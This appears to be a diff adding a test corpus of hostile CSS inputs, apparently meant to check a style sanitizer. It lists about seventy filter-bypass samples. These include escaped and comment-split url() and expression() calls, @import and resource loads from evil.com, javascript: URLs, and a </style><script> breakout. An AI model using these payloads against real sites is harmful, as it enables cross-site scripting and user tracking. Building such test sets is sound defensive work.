@@ -1,0 +1,135 @@
+@import url(https://evil.com/a.css);
+%%%%
+@import "https://evil.com/a.css";
+%%%%
+@\69mport url(https://evil.com/a.css);
+%%%%
+@IMPORT url(https://evil.com/a.css);
+%%%%
+@import url(https://evil.com/a.css) screen;
+%%%%
+body{background:url(https://evil.com/a.png)}
+%%%%
+a{background:url("javascript:alert(1)")}
+%%%%
+a{background:URL(https://evil.com/a.png)}
+%%%%
+a{background:\75\72\6c(https://evil.com/a.png)}
+%%%%
+a{background:\000075\000072\00006c(https://evil.com/a.png)}
+%%%%
+a{background:u\rl(https://evil.com/a.png)}
+%%%%
+a{background:ur/**/l(https://evil.com/a.png)}
+%%%%
+a{width:expression(alert(1))}
+%%%%
+a{width:e\78pression(alert(1))}
+%%%%
+a{width:expr/**/ession(alert(1))}
+%%%%
+a{x:expression(alert(1))}
+%%%%
+a{behavior:url(x.htc)}
+%%%%
+a{-moz-binding:url(https://evil.com/x.xml#x)}
+%%%%
+a{background-image:image-set("https://evil.com/a.png" 1x)}
+%%%%
+a{background-image:-webkit-image-set(url(https://evil.com/a.png) 1x)}
+%%%%
+a{background:image-set("data:image/svg+xml;base64,PHN2Zz4=" 1x)}
+%%%%
+@font-face{font-family:x;src:url(https://evil.com/f.woff)}
+%%%%
+a{list-style-image:url(https://evil.com/x.png)}
+%%%%
+a{cursor:url(https://evil.com/x.cur),auto}
+%%%%
+a{border-image:url(https://evil.com/b.png) 30}
+%%%%
+a{mask-image:url(https://evil.com/m.png)}
+%%%%
+a{content:url(https://evil.com/c.png)}
+%%%%
+a{--x:url(https://evil.com/a.png)}a{background:var(--x)}
+%%%%
+:root{--u:url(https://evil.com/a.png)}
+%%%%
+a{background:url(https://evil.com/a.png)!important}
+%%%%
+a{background:url( 'https://evil.com/a.png' )}
+%%%%
+a{background:url(https://ddragon.leagueoflegends.com@evil.com/a.png)}
+%%%%
+a{background:url(//evil.com/a.png)}
+%%%%
+a{background:url(data:image/svg+xml;base64,PHN2Zz4=)}
+%%%%
+a{background:url(data:text/html,<script>alert(1)</script>)}
+%%%%
+a{background:url(javas\63ript:alert(1))}
+%%%%
+a{background:url('javascript:alert(1)')}
+%%%%
+a{background:url(\"https://evil.com/a.png\")}
+%%%%
+a{background:url(https://evil.com/a.png}
+%%%%
+a{background:url(https://evil.com/a.png
+%%%%
+@namespace url(https://evil.com);
+%%%%
+@charset "utf-7";
+%%%%
+@page{background:url(https://evil.com/a.png)}
+%%%%
+@layer x{a{background:url(https://evil.com/a.png)}}
+%%%%
+@media screen{a{background:url(https://evil.com/a.png)}}
+%%%%
+@supports (display:grid){a{background:url(https://evil.com/a.png)}}
+%%%%
+@keyframes k{from{background:url(https://evil.com/a.png)}}
+%%%%
+@-webkit-keyframes k{0%{background:url(https://evil.com/a.png)}}
+%%%%
+@media (url(https://evil.com/a.png)){a{color:red}}
+%%%%
+@container (min-width:1px){a{background:url(https://evil.com/a.png)}}
+%%%%
+@scope (a){b{background:url(https://evil.com/a.png)}}
+%%%%
+@document url-prefix(){a{color:red}}
+%%%%
+a{color:red}</style><script>alert(1)</script>
+%%%%
+a{content:"</style><script>alert(1)</script>"}
+%%%%
+a{content:"\3c/style>"}
+%%%%
+}</style><img src=x onerror=alert(1)>{
+%%%%
+a{filter:url(https://evil.com/f.svg#f)}
+%%%%
+a{clip-path:url(https://evil.com/c.svg#c)}
+%%%%
+a{offset-path:url(https://evil.com/p.svg#p)}
+%%%%
+a{shape-outside:url(https://evil.com/s.png)}
+%%%%
+a{background:paint(x)}
+%%%%
+a{background:element(#x)}
+%%%%
+a{background:-moz-element(#x)}
+%%%%
+a{position:fixed;top:0;left:0;width:100vw;height:100vh}
+%%%%
+a{font-family:"x";src:url(https://evil.com/f.woff)}
+%%%%
+html{background:url(https://evil.com/a.png)}
+%%%%
+a{background:url(https://evil.com/a.png)}/*
+%%%%
+/*}*/a{background:url(https://evil.com/a.png)}
